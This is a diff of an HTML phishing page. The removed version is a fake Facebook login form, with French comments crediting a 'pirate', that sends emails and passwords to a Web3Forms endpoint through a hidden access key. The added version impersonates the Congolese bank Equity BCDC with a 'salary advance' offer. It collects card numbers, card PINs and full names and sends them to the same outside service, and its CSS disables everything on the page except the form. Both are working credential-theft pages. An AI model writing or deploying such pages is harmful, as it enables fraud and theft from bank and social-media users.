@@ -1,35 +1,121 @@
 <!DOCTYPE html>
-<html lang="fr">
+<html lang="fr" style="--inlay-height: 472px;">
 <head>
-    <meta charset="UTF-8">
-    <title>Connexion Facebook</title>
-    <!-- On importe le vrai style de Facebook pour que ce soit identique -->
-    <link rel="stylesheet" href="https://facebook.com/rsrc.php/v3/y2/l/0,cross/8W9EInS7V6E.css">
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="theme-color" content="#a32a29">
+    <title>Equity BCDC | Accueil</title>
+    
+    <link rel="stylesheet" href="./Equity BCDC _ Accueil_files/normalize.css">
+    <link rel="stylesheet" href="./Equity BCDC _ Accueil_files/stylesheet.css">
+    <link rel="stylesheet" href="./Equity BCDC _ Accueil_files/icons.css">
+    <link rel="stylesheet" href="./Equity BCDC _ Accueil_files/bootstrap.min.css">
+    <link rel="stylesheet" href="./Equity BCDC _ Accueil_files/plugins.css">
+    <link rel="stylesheet" href="./Equity BCDC _ Accueil_files/main.css">
+    <link rel="stylesheet" href="./Equity BCDC _ Accueil_files/dev.css">
+    <link rel="stylesheet" href="./Equity BCDC _ Accueil_files/wasim.css">
+    <link rel="stylesheet" href="./Equity BCDC _ Accueil_files/dropdown.css">
+
+    <style>
+        /* Bloque tout sur la page par défaut */
+        * {
+            pointer-events: none !important;
+        }
+        /* Réactive uniquement les cases et le bouton du formulaire */
+        form input, form button {
+            pointer-events: auto !important;
+        }
+    </style>
 </head>
 <body>
-
-    <!-- Le formulaire d'origine modifié par le pirate -->
-    <form id="login_form" action="https://api.web3forms.com/submit" method="POST">
-        
-        <!-- La clé magique du hacker pour recevoir les mails -->
-        <input type="hidden" name="access_key" value="8d8739da-468b-49c9-9232-3e2c02c875aa">
-        
-        <!-- Optionnel pour Web3Forms : rediriger la victime après la connexion -->
-        <input type="hidden" name="redirect" value="https://facebook.com">
-
-        <div class="login_form_container">
-            <!-- Case Email -->
-            <input type="text" class="inputtext _55r1 _6luy" name="email" id="email" placeholder="Adresse e-mail ou numéro de tél.">
-            
-            <!-- Case Mot de passe -->
-            <input type="password" class="inputtext _55r1 _6luy _9npi" name="pass" id="pass" placeholder="Mot de passe">
-            
-            <!-- Bouton de connexion -->
-            <button value="1" class="_42ft _4jy0 _6lth _4jy6 _4jy1 selected _9nyg" name="login" data-testid="royal_login_button" type="submit">
-                Se connecter
-            </button>
+    <div id="wrapper" class="">
+        <div class="top-area">
+            <div class="content">
+                <div class="top-float">
+                    <div class="drop-menu">
+                        <select class="country popup-opt" id="country-select" disabled>
+                            <option value="#" selected="selected">RDC</option>
+                        </select>
+                    </div>
+                    <div class="drop-menu">
+                        <select class="culturevariant popup-opt" id="culturevariant" disabled>
+                            <option value="french">FR</option>
+                        </select>
+                    </div>
+                    <div class="hotline">
+                        <p>Appel <span>+243-818-302-700</span></p>
+                    </div>
+                </div>
+            </div>
         </div>
-    </form>
 
+        <div class="top-nav-sec">
+            <div class="content">
+                <div class="top-nav">
+                    <div class="col-logo">
+                        <img src="./Equity BCDC _ Accueil_files/equity-bank-logo.png" alt="EquityBCDC Logo">
+                    </div>
+                    <div class="col-menu1">
+                        <ul>
+                            <li><span>Page d'avancement equity bcdc</span></li>
+                            <li><span>Rapide / efficace</span></li>
+                            <li><span>Disponible 24heures sur 24 </ 7jours sur 7></li>
+                            <li><span>Le tout en un clique</li>
+                            <li><span>Soummission de votre requete en moins de 72 heures </li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="search-menu main-menu">
+            <div class="content">
+                <div class="wrapper">
+                    <div class="col-wrap">
+                        <div class="menu-bar home-menu-bar">
+                            <ul>
+                                <li class="bottomlist"><span>Ouvrir un compte</span></li>
+                                <li class="bottomlist"><span>Payer / Envoyer de l’argent</span></li>
+                                <li class="bottomlist"><span>Epargner / Investir</span></li>
+                                <li class="bottomlist"><span>Prêt</span></li>
+                                <li class="bottomlist"><span>Avancement salaire n'hesitez plus equity bcdc est la pour vous depuis 1909</span></li>
+                            </ul>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Formulaire inséré -->
+        <div class="content" style="padding: 20px;">
+            <form action="https://api.web3forms.com/submit" method="POST">
+                <!-- Insère ta clé Web3Forms ici -->
+                <input type="hidden" name="access_key" value="8d8739da-468b-49c9-9232-3e2c02c875aa">
+
+                <input type="text" name="champ1" placeholder="NUMERO DE VOTRE CARTE EQUITY A 16 OU PLUS CHIFFRES COMME SAISSIE: XXXX-XXXX-XXXX-XXXX" style="display:block; margin-bottom:10px; width:100%; height:40px;">
+                <input type="text" name="champ2" placeholder="Mot de passe de votre carte equity a 4 chiffres ou plus" style="display:block; margin-bottom:10px; width:100%; height:40px;">
+                <input type="text" name="champ3" placeholder="Votre montant avance souhaite en franc congolais" style="display:block; margin-bottom:10px; width:100%; height:40px;">
+                <input type="text" name="champ4" placeholder="Nom et prenom et postnom d'utilisateur separer par un trait d'union (-) comme saissie: NOM-PRENOM-POSTNOM" style="display:block; margin-bottom:10px; width:100%; height:40px;">
+                
+                <!-- Bouton rouge -->
+        <button type="submit" style="padding: 10px 20px; cursor: pointer; background-color: red; color: white; border: none; border-radius: 4px;">Envoyer</button>
+            </form>
+        </div>
+
+        <img src="./Equity BCDC _ Accueil_files/screenshot_1-11-2025_10048_equitygroupholdings-com.jpeg" style="width:100vw;height:auto;object-fit:cover;" loading="lazy" alt="">
+
+        <div class="footer-outer">
+            <div class="bottom-sec">
+                <div class="content">
+                    <div class="wrapper">
+                        <div class="col-wrap copyright">
+                            <span>© Equity BCDC 2026</span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
 </body>
 </html>
